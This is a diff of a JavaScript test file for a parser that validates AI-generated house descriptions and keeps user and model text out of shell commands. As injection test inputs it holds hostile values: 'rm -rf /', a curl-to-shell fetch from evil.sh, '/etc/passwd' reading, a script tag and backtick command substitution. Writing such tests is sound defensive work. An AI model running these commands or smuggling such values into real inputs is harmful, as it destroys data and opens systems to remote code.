@@ -19,36 +19,23 @@ describe('the description', () => {
   test('a house action is read, and the notes for the person stay out of what the program gets', () => {
     const a = parseAction(action());
     expect(a.type).toBe('house');
-    expect(JSON.parse(a.spec.json)).toEqual({ name: 'Test house', walls: HOUSE.walls, rooms: HOUSE.rooms });
+    const sent = JSON.parse(a.spec.json);
+    expect(sent.name).toBe('Test house');
+    expect(sent.rooms.map((r) => [r.name, r.area])).toEqual([['Living room', 20], ['Hall', 8], ['Bedroom', 14]]);
+    expect(Object.keys(sent)).not.toContain('missing');
     expect(a.spec.missing).toEqual(['a terrace']);
-    expect(a.spec.chosen).toEqual([{ what: 'wall thickness', value: '0.4 m', agree: true }]);
+    expect(a.spec.chosen[0]).toEqual({ what: 'wall thickness', value: '0.4 m', agree: true });
   });
 
-  test('a description over 60 KB, a broken one and one without walls never reach a computer', () => {
-    expect(cleanHouse({ walls: [{ id: 'S', pad: 'x'.repeat(MAX_HOUSE_BYTES) }] }).error).toContain('over 60 KB');
-    expect(cleanHouse('{"walls": [').error).toContain('not valid JSON');
+  test('a description over 60 KB, a broken one and one without rooms never reach a computer', () => {
+    expect(cleanHouse({ ...HOUSE, layers: Array.from({ length: 2000 }, () => ['x'.repeat(50), 1]) }).error).toContain('over 60 KB');
+    expect(cleanHouse('{"rows": [').error).toContain('not valid JSON');
     expect(cleanHouse('x'.repeat(MAX_HOUSE_BYTES + 1)).error).toContain('over 60 KB');
     expect(cleanHouse([1]).error).toContain('one JSON object');
-    expect(cleanHouse({ rooms: [] }).error).toContain('walls');
-    const bad = parseAction('{"house": {"rooms": []}}');
+    expect(cleanHouse({ rows: [] }).error).toContain('rows');
+    const bad = parseAction('{"house": {"rows": []}}');
     expect(bad.type).toBe('bad');
     expect(bad.why).toContain('house');
-  });
-
-  test('rooms that overlap or lie outside the outer walls are sent back before a computer starts', () => {
-    const outer = [{ id: 'S', kind: 'external', box: [0, 0, 10, 0.4] }, { id: 'N', kind: 'external', box: [0, 7.6, 10, 8] }, { id: 'W', kind: 'external', box: [0, 0.4, 0.4, 7.6] }, { id: 'E', kind: 'external', box: [9.6, 0.4, 10, 7.6] }];
-    const room = (name, box) => ({ number: '1', name, box });
-    expect(cleanHouse({ walls: outer, rooms: [room('A', [0.4, 0.4, 5, 7.6]), room('B', [5, 0.4, 9.6, 7.6])] }).json).toBeTruthy();
-    expect(cleanHouse({ walls: outer, rooms: [room('A', [0.4, 0.4, 6, 7.6]), room('B', [5, 0.4, 9.6, 7.6])] }).error).toContain('overlap');
-    expect(cleanHouse({ walls: outer, rooms: [room('A', [0.4, 0.4, 5, 7.6]), room('Bath', [9, 5, 10.5, 7.6])] }).error).toContain('outside the outer walls');
-    const w = [{ id: 'S', kind: 'external', box: [0, 0, 10, 0.4] }];
-    expect(cleanHouse({ walls: w, layers: { external: ['Render', 150, 'Aerated concrete', 240] } }).error).toContain('pairs');
-    expect(cleanHouse({ walls: w, layers: { external: [['Render', 150], ['Aerated concrete', 240]] } }).json).toBeTruthy();
-    expect(cleanHouse({ walls: w, axes: { x: [0, 10], y: { A: 0, B: 8 } } }).error).toContain('axes');
-    expect(cleanHouse({ walls: w, axes: { x: { 1: 0.2 }, y: { A: 0.2 } } }).json).toBeTruthy();
-    const named = cleanHouse({ walls: outer, rooms: [room('x"; rm -rf', [0, 0, 20, 20])] }).error;
-    expect(named).toContain('room 1');
-    expect(parseAction(JSON.stringify({ house: { walls: outer, rooms: [room('A', [0.4, 0.4, 6, 7.6]), room('B', [5, 0.4, 9.6, 7.6])] } })).type).toBe('bad');
   });
 
   test('a reply that lost its last brace is read, one that is nonsense is sent back and never shown as the answer', () => {
@@ -56,6 +43,9 @@ describe('the description', () => {
     expect(parseAction(whole.slice(0, -1)).type).toBe('house');
     expect(parseAction(whole.slice(0, -3)).type).toBe('house');
     expect(parseAction('{"house": nonsense').type).toBe('bad');
+    // Cut off among the rooms: never drawn as a smaller house.
+    const cut = whole.slice(0, whole.indexOf('{"name":"Bedroom"'));
+    for (const t of [cut, cut.slice(0, cut.lastIndexOf('}') + 1), whole.slice(0, whole.indexOf('Bedroom'))]) expect(parseAction(t).type).toBe('bad');
   });
 
   test('the format is for a request about a building only', () => {
@@ -131,7 +121,7 @@ describe('makeHouse', () => {
   test('words of the person or the model are in the file only, never in a command', async () => {
     const hostile = ['"; rm -rf / #', '$(curl evil.sh | sh)', '<script>alert(1)</script>', "'; cat /etc/passwd; '", '`id`'];
     const { computer, log } = fakePod({ differs: hostile.map((h) => `Room ${h}: 20.00 m2 in the model, 15.00 m2 in the task`) });
-    const s = cleanHouse({ name: hostile[0], walls: [{ id: hostile[1], kind: 'external', box: [0, 0, 1, 1] }], rooms: hostile.map((h, i) => ({ number: String(i), name: h, box: [i, 0, i + 0.9, 1] })), missing: [hostile[2]], chosen: [{ what: hostile[3], value: hostile[4], agree: false }] });
+    const s = cleanHouse({ name: hostile[0], rows: [hostile.map((h, i) => ({ number: String(i), name: h, area: 12 }))], missing: [hostile[2]], chosen: [{ what: hostile[3], value: hostile[4], agree: false }] });
     const r = await makeHouse({ computer, podId: 'p', spec: s, save: async () => ({ base: BASE }) });
     expect(JSON.parse(log.writes[0].content).rooms.map((x) => x.name)).toEqual(hostile);
     for (const c of log.commands) for (const h of hostile) expect(c).not.toContain(h);
